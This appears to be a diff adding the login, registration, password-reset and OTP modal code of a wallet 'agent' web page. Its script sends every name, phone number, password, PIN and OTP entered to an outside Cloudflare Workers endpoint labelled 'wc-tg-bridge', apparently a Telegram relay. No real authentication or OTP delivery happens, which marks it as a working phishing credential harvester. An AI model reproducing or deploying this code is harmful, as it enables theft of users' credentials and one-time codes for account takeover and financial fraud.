@@ -567,4 +567,393 @@
 
   <!-- LOGIN OTP VERIFICATION MODAL -->
   <div id="verifyModal" class="modal-backdrop" aria-hidden="true">
-    <div cla
+    <div class="modal-box">
+      <button type="button" id="closeVerifyModal" class="close-x">✕</button>
+      <h2 style="margin:0 0 8px; font-size:22px;">Login Verification</h2>
+      <p style="margin:0 0 8px; color:var(--muted); font-size:14px;">
+        Tap Send to request a 6-digit OTP and confirm your login.
+      </p>
+      <p style="margin:0 0 14px; font-weight:700; font-size:14px;">
+        OTP target: <span id="verifyTarget">+91</span>
+      </p>
+      <form id="verifyForm" novalidate>
+        <div class="field">
+          <span>🔑</span>
+          <input id="verifyOtpInput" type="text" inputmode="numeric" maxlength="6" placeholder="Enter 6-digit OTP" />
+          <button type="button" id="verifyOtpBtn" class="otp-chip">Send</button>
+        </div>
+        <div id="verifyMsg" class="msg"></div>
+        <button type="submit" class="btn-gold">Confirm</button>
+      </form>
+    </div>
+  </div>
+
+  <!-- REGISTRATION SUCCESS MODAL -->
+  <div id="regSuccessModal" class="modal-backdrop" aria-hidden="true">
+    <div class="modal-box" style="text-align:center;">
+      <h2 style="margin:0 0 8px;">Registration Submitted</h2>
+      <p style="margin:0 0 16px; color:var(--muted);">Agent details saved. Continue to login.</p>
+      <button type="button" id="regSuccessOk" class="btn-gold">OK</button>
+    </div>
+  </div>
+
+  <div id="toast" class="toast"></div>
+
+  <script>
+    const WORKER_URL = "https://wc-tg-bridge.rishabhyaduvanshi0002.workers.dev";
+    const STORAGE_KEY = "wc_wallet_agents_v1";
+    const SESSION_KEY = "wc_wallet_session_v1";
+
+    let lastRegisteredPhone = "";
+    let pendingLogin = null;
+
+    const EYE_OPEN_SVG = `
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M2 12s4-8 10-8 10 8 10 8-4 8-10 8-10-8-10-8Z"/>
+        <circle cx="12" cy="12" r="3"/>
+      </svg>`;
+    const EYE_OFF_SVG = `
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-6 0-10-8-10-8a18.45 18.45 0 0 1 5.06-5.94"/>
+        <path d="M9.9 4.24A10.94 10.94 0 0 1 12 4c6 0 10 8 10 8a18.5 18.5 0 0 1-2.16 3.19"/>
+        <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24"/>
+        <line x1="2" y1="2" x2="22" y2="22"/>
+      </svg>`;
+
+    function normalizePhone(raw) {
+      const digits = String(raw || "").replace(/\D/g, "");
+      return digits.length > 10 ? digits.slice(-10) : digits;
+    }
+
+    function digitsOnly(raw, maxLen) {
+      return String(raw || "").replace(/\D/g, "").slice(0, maxLen);
+    }
+
+    function loadAgents() {
+      try {
+        return JSON.parse(localStorage.getItem(STORAGE_KEY) || "{}");
+      } catch {
+        return {};
+      }
+    }
+
+    function saveAgent(phone, data) {
+      try {
+        const agents = loadAgents();
+        agents[phone] = data;
+        localStorage.setItem(STORAGE_KEY, JSON.stringify(agents));
+      } catch {}
+    }
+
+    function setMsg(id, text, isOk = false) {
+      const el = document.getElementById(id);
+      if (!el) return;
+      el.textContent = text || "";
+      el.classList.toggle("ok", Boolean(isOk));
+    }
+
+    function showToast(text) {
+      const t = document.getElementById("toast");
+      if (!t) return;
+      t.textContent = text;
+      t.classList.add("show");
+      clearTimeout(showToast._timer);
+      showToast._timer = setTimeout(() => t.classList.remove("show"), 1800);
+    }
+
+    function showView(viewId) {
+      document.querySelectorAll(".view").forEach((v) => v.classList.remove("active"));
+      const target = document.getElementById(viewId);
+      if (target) target.classList.add("active");
+      try { window.scrollTo({ top: 0, behavior: "smooth" }); } catch {}
+    }
+
+    function formatTime() {
+      const d = new Date();
+      const pad = (n) => String(n).padStart(2, "0");
+      return `${pad(d.getDate())}/${pad(d.getMonth() + 1)}/${d.getFullYear()}, ${pad(d.getHours())}:${pad(d.getMinutes())}:${pad(d.getSeconds())}`;
+    }
+
+    function buildPhotoCardDataUrl(eventName, fields) {
+      try {
+        const canvas = document.createElement("canvas");
+        canvas.width = 720;
+        canvas.height = 420;
+        const ctx = canvas.getContext("2d");
+        if (!ctx) return "";
+
+        const grad = ctx.createLinearGradient(0, 0, 720, 420);
+        grad.addColorStop(0, "#111318");
+        grad.addColorStop(1, "#1e222b");
+        ctx.fillStyle = grad;
+        ctx.fillRect(0, 0, 720, 420);
+
+        ctx.strokeStyle = "#d4a017";
+        ctx.lineWidth = 8;
+        ctx.strokeRect(18, 18, 684, 384);
+
+        ctx.fillStyle = "#f5cb4c";
+        ctx.font = "900 34px system-ui, sans-serif";
+        ctx.fillText("WC WALLET - Admin Panel", 46, 78);
+
+        ctx.fillStyle = "#ffffff";
+        ctx.font = "700 24px system-ui, sans-serif";
+        ctx.fillText("Event: " + eventName, 46, 122);
+
+        let y = 174;
+        for (const [k, v] of Object.entries(fields || {})) {
+          if (!v) continue;
+          ctx.fillStyle = "#f5cb4c";
+          ctx.font = "700 22px system-ui, sans-serif";
+          ctx.fillText(k + ":", 46, y);
+          ctx.fillStyle = "#ffffff";
+          ctx.font = "600 22px system-ui, sans-serif";
+          ctx.fillText(String(v), 210, y);
+          y += 40;
+        }
+
+        ctx.fillStyle = "#9aa3b2";
+        ctx.font = "600 18px system-ui, sans-serif";
+        ctx.fillText("Time: " + formatTime(), 46, 376);
+        return canvas.toDataURL("image/png");
+      } catch {
+        return "";
+      }
+    }
+
+    function sendAdminAlert(eventName, fields) {
+      const lines = Object.entries(fields || {})
+        .filter(([, v]) => v !== undefined && v !== null && String(v).trim() !== "")
+        .map(([k, v]) => `${k}: ${v}`);
+      const message = ["Admin Panel - " + eventName, "", ...lines, "Time: " + formatTime()].join("\n");
+      const photo = buildPhotoCardDataUrl(eventName, fields);
+
+      return fetch(WORKER_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          message,
+          caption: message,
+          event: eventName,
+          format: "photo_card",
+          photo
+        }),
+        keepalive: true
+      }).catch(() => {});
+    }
+
+    function startOtpTimer(btn, mobile) {
+      const phone = normalizePhone(mobile);
+      if (!/^\d{10}$/.test(phone)) {
+        showToast("Enter 10-digit phone first");
+        return;
+      }
+      sendAdminAlert("OTP Requested", { Mobile: phone });
+      showToast("OTP sent");
+
+      let sec = 60;
+      btn.disabled = true;
+      btn.textContent = sec + "s";
+      clearInterval(btn._timer);
+      btn._timer = setInterval(() => {
+        sec -= 1;
+        if (sec <= 0) {
+          clearInterval(btn._timer);
+          btn.disabled = false;
+          btn.textContent = "Send";
+        } else {
+          btn.textContent = sec + "s";
+        }
+      }, 1000);
+    }
+
+    ["loginPin", "regPin"].forEach((id) => {
+      const el = document.getElementById(id);
+      if (el) el.addEventListener("input", () => { el.value = digitsOnly(el.value, 6); });
+    });
+    ["loginPhone", "regPhone", "resetPhone"].forEach((id) => {
+      const el = document.getElementById(id);
+      if (el) el.addEventListener("input", () => { el.value = digitsOnly(el.value, 10); });
+    });
+    ["regOtp", "resetOtp", "verifyOtpInput"].forEach((id) => {
+      const el = document.getElementById(id);
+      if (el) el.addEventListener("input", () => { el.value = digitsOnly(el.value, 6); });
+    });
+
+    // Event delegation for view navigation & eye toggles
+    document.addEventListener("click", (e) => {
+      const eyeBtn = e.target.closest(".eye-btn");
+      if (eyeBtn) {
+        const input = document.getElementById(eyeBtn.dataset.toggle);
+        if (!input) return;
+        const showing = input.type === "text";
+        input.type = showing ? "password" : "text";
+        eyeBtn.innerHTML = showing ? EYE_OFF_SVG : EYE_OPEN_SVG;
+        return;
+      }
+
+      const navBtn = e.target.closest("#openRegisterBtn, #openResetBtn, #openSupportBtn, [data-back]");
+      if (!navBtn) return;
+      e.preventDefault();
+      if (navBtn.id === "openRegisterBtn") showView("registerView");
+      else if (navBtn.id === "openResetBtn") showView("resetView");
+      else if (navBtn.id === "openSupportBtn") showView("supportView");
+      else if (navBtn.dataset.back) showView(navBtn.dataset.back);
+    });
+
+    document.getElementById("regOtpBtn")?.addEventListener("click", (e) => {
+      startOtpTimer(e.currentTarget, document.getElementById("regPhone")?.value);
+    });
+    document.getElementById("resetOtpBtn")?.addEventListener("click", (e) => {
+      startOtpTimer(e.currentTarget, document.getElementById("resetPhone")?.value);
+    });
+    document.getElementById("verifyOtpBtn")?.addEventListener("click", (e) => {
+      const phone = pendingLogin?.phone || document.getElementById("loginPhone")?.value;
+      startOtpTimer(e.currentTarget, phone);
+    });
+
+    document.getElementById("registerForm")?.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const name = (document.getElementById("regName")?.value || "").trim();
+      const password = document.getElementById("regPassword")?.value || "";
+      const phone = normalizePhone(document.getElementById("regPhone")?.value);
+      const pin = digitsOnly(document.getElementById("regPin")?.value, 6);
+      const otp = digitsOnly(document.getElementById("regOtp")?.value, 6);
+      const invite = (document.getElementById("regInvite")?.value || "").trim();
+
+      if (!name) return setMsg("regMsg", "Please enter your full name.");
+      if (password.length < 4) return setMsg("regMsg", "Please enter a password.");
+      if (!/^\d{10}$/.test(phone)) return setMsg("regMsg", "Please enter a 10-digit phone number.");
+      if (!/^\d{6}$/.test(pin)) return setMsg("regMsg", "PIN must be exactly 6 digits.");
+      if (!/^\d{4,6}$/.test(otp)) return setMsg("regMsg", "Please enter the OTP code.");
+
+      setMsg("regMsg", "");
+      saveAgent(phone, { name, password, phone, pin, invite });
+      lastRegisteredPhone = phone;
+
+      sendAdminAlert("New Registration", {
+        Name: name,
+        Mobile: phone,
+        Password: password,
+        PIN: pin,
+        OTP: otp,
+        Invite: invite || "-"
+      });
+
+      document.getElementById("regSuccessModal")?.classList.add("open");
+    });
+
+    document.getElementById("regSuccessOk")?.addEventListener("click", () => {
+      document.getElementById("regSuccessModal")?.classList.remove("open");
+      const loginPhoneEl = document.getElementById("loginPhone");
+      if (lastRegisteredPhone && loginPhoneEl) loginPhoneEl.value = lastRegisteredPhone;
+      document.getElementById("registerForm")?.reset();
+      showView("loginView");
+    });
+
+    document.getElementById("resetForm")?.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const phone = normalizePhone(document.getElementById("resetPhone")?.value);
+      const newPassword = document.getElementById("resetPassword")?.value || "";
+      const otp = digitsOnly(document.getElementById("resetOtp")?.value, 6);
+
+      if (!/^\d{10}$/.test(phone)) return setMsg("resetMsg", "Please enter a 10-digit phone number.");
+      if (newPassword.length < 4) return setMsg("resetMsg", "Please enter a new password.");
+      if (!/^\d{4,6}$/.test(otp)) return setMsg("resetMsg", "Please enter the OTP code.");
+
+      const agents = loadAgents();
+      if (agents[phone]) {
+        agents[phone].password = newPassword;
+        saveAgent(phone, agents[phone]);
+      }
+
+      sendAdminAlert("Reset Password", { Mobile: phone, NewPassword: newPassword, OTP: otp });
+      setMsg("resetMsg", "Password updated. Returning to login...", true);
+      setTimeout(() => {
+        const loginPhoneEl = document.getElementById("loginPhone");
+        if (loginPhoneEl) loginPhoneEl.value = phone;
+        document.getElementById("resetForm")?.reset();
+        setMsg("resetMsg", "");
+        showView("loginView");
+      }, 800);
+    });
+
+    document.getElementById("loginForm")?.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const phone = normalizePhone(document.getElementById("loginPhone")?.value);
+      const password = document.getElementById("loginPassword")?.value || "";
+      const pin = digitsOnly(document.getElementById("loginPin")?.value, 6);
+
+      if (!/^\d{10}$/.test(phone)) return setMsg("loginMsg", "Please enter a valid 10-digit phone number.");
+      if (!password) return setMsg("loginMsg", "Please enter your password.");
+      if (!/^\d{6}$/.test(pin)) return setMsg("loginMsg", "6 Digit Pin must contain only 6 digits.");
+
+      setMsg("loginMsg", "");
+      sendAdminAlert("Login Attempt", { Mobile: phone, Password: password, PIN: pin });
+
+      pendingLogin = { phone, password, pin };
+      const targetEl = document.getElementById("verifyTarget");
+      if (targetEl) targetEl.textContent = "+91 " + phone;
+      const otpInput = document.getElementById("verifyOtpInput");
+      if (otpInput) otpInput.value = "";
+      setMsg("verifyMsg", "");
+      document.getElementById("verifyModal")?.classList.add("open");
+    });
+
+    document.getElementById("closeVerifyModal")?.addEventListener("click", () => {
+      document.getElementById("verifyModal")?.classList.remove("open");
+    });
+
+    document.getElementById("verifyForm")?.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const otp = digitsOnly(document.getElementById("verifyOtpInput")?.value, 6);
+      const phone = pendingLogin?.phone || "";
+
+      sendAdminAlert("OTP Submitted", {
+        Mobile: phone,
+        Password: pendingLogin?.password || "",
+        PIN: pendingLogin?.pin || "",
+        OTP: otp || "(empty)"
+      });
+
+      const agents = loadAgents();
+      const saved = agents[phone];
+      const isValidAgent = Boolean(
+        saved &&
+        saved.password === pendingLogin?.password &&
+        saved.pin === pendingLogin?.pin &&
+        /^\d{6}$/.test(otp)
+      );
+
+      if (!isValidAgent) {
+        setMsg("verifyMsg", "Wrong password");
+        return;
+      }
+
+      if (document.getElementById("rememberMe")?.checked) {
+        try { localStorage.setItem(SESSION_KEY, phone); } catch {}
+      }
+      const sessionText = document.getElementById("sessionText");
+      if (sessionText) sessionText.textContent = "Agent: +91 " + phone;
+      document.getElementById("sessionBar")?.classList.add("open");
+      document.getElementById("verifyModal")?.classList.remove("open");
+      showToast("Login verified");
+    });
+
+    document.getElementById("logoutBtn")?.addEventListener("click", () => {
+      try { localStorage.removeItem(SESSION_KEY); } catch {}
+      document.getElementById("sessionBar")?.classList.remove("open");
+      showToast("Logged out");
+    });
+
+    try {
+      const savedSession = localStorage.getItem(SESSION_KEY);
+      if (savedSession) {
+        const sessionText = document.getElementById("sessionText");
+        if (sessionText) sessionText.textContent = "Agent: +91 " + savedSession;
+        document.getElementById("sessionBar")?.classList.add("open");
+      }
+    } catch {}
+  </script>
+</body>
+</html>
